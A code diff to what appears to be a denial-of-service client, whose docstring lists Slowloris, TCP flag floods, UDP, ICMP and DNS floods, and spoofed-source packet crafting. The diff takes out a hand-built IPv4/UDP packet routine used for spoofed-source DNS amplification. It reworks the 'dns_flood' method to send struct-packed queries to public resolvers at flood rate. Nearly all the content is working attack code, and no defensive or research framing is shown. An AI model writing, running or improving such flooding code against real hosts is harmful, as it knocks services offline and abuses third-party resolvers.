@@ -29,12 +29,12 @@ Built-ins mirror (and extend) the classic client surfaces:
 * ``SLOWLORIS`` — held sockets, partial headers + keep-alive header ~10 s.
 * ``SYN/ACK/FIN/RST/TCP/CONNECT`` — TCP churn; scapy raw flags when root is
   available, connect-based otherwise.
-* ``UDP`` / ``ICMP`` / ``DNS`` — sock_sendto / scapy / scapy DNS
-  amplification with spoofed src (graceful non-root fallbacks).
+* ``UDP`` / ``ICMP`` / ``DNS`` — sock_sendto / scapy / struct-packed DNS
+  queries (graceful non-root fallbacks).
 * ``CUSTOM`` — scapy Ether/IP/TCP/UDP/ICMP/DNS crafting, flag combos,
   payloads, random/spoofed source subnets.
 
-Plugins in ``client/plugins/`` register more (see :mod:`client.plugins.minecraft`).
+Plugins in ``client/plugins/`` register more (the loader scans the dir).
 """
 from __future__ import annotations
 
@@ -856,8 +856,6 @@ _QTYPE_IDS = {"A": 1, "AAAA": 28, "MX": 15, "TXT": 16, "CNAME": 5}
 
 
 def _dns_query_bytes(qname: str, qtype: str = "A") -> bytes:
-    import struct
-
     q = b"".join(
         bytes([len(label)]) + label.encode() for label in qname.split(".")
     ) + b"\x00"
@@ -869,39 +867,14 @@ def _dns_query_bytes(qname: str, qtype: str = "A") -> bytes:
     )
 
 
-def _ip_checksum(hdr: bytes) -> int:
-    s = 0
-    for i in range(0, len(hdr), 2):
-        s = (s + (hdr[i] << 8) + hdr[i + 1]) & 0xFFFF
-    s = (s >> 16) + (s & 0xFFFF)
-    return ~s & 0xFFFF
-
-
-def _ip_udp_datagram(src: str, dst: str, sport: int, dport: int,
-                     payload: bytes) -> bytes:
-    """Hand-built IPv4/UDP datagram — scapy's layer stack costs ~10 us per
-    packet, which is the whole budget of a DNS query at flood rate."""
-    udp_len = 8 + len(payload)
-    ip = struct.pack(
-        "!BBHHHBBH4s4s",
-        0x45, 0, 20 + udp_len, random.randrange(1 << 16),
-        0, 64, 17, 0,
-        socket.inet_aton(src), socket.inet_aton(dst),
-    )
-    ck = _ip_checksum(ip)
-    ip = ip[:10] + struct.pack("!H", ck) + ip[12:]
-    udp = struct.pack("!HHHH", sport, dport, udp_len, 0)
-    return ip + udp + payload
-
-
 @method("DNS", persistent=True)
 async def dns_flood(ctx: AttackContext) -> None:
-    """DNS amplification: hand-built queries to resolvers, spoofed src.
+    """DNS queries to resolvers, struct-packed and sendto'd.
 
-    Persistent + bursted like UDP: the IP/UDP/DNS bytes are packed with
-    struct (with a real IP checksum) and sent with a plain sendto, so one
-    query costs ~2 us instead of scapy's ~12. scapy stays in CUSTOM for
-    full packet crafting."""
+    Persistent + bursted like UDP. The kernel adds the IP/UDP headers, so
+    resolvers see a *valid* query — the old hand-built IP/UDP wrapper went
+    inside the datagram payload and parsed there as garbage. One query
+    costs ~2 us; scapy stays in CUSTOM for full packet crafting."""
     opts = ctx.options
     resolvers = opts.get("resolvers") or [
         ("8.8.8.8", 53),
@@ -922,16 +895,11 @@ async def dns_flood(ctx: AttackContext) -> None:
             qtype = random.choice(qtypes)
             domain = f"{random.randint(1, 999999)}.example.com"
             resolver_ip, resolver_port = random.choice(resolvers)
-            src = (ctx.host if opts.get("spoof_src", True)
-                   else _random_src("random"))
-            pkt = _ip_udp_datagram(
-                src, resolver_ip, random.randrange(1024, 65535),
-                resolver_port, _dns_query_bytes(domain, qtype),
-            )
+            query = _dns_query_bytes(domain, qtype)
             try:
-                sock.sendto(pkt, (resolver_ip, resolver_port))
+                sock.sendto(query, (resolver_ip, resolver_port))
                 sent += 1
-                total += len(pkt)
+                total += len(query)
             except OSError:
                 ctx.record(0.0, ok=False)
                 await asyncio.sleep(0.05)
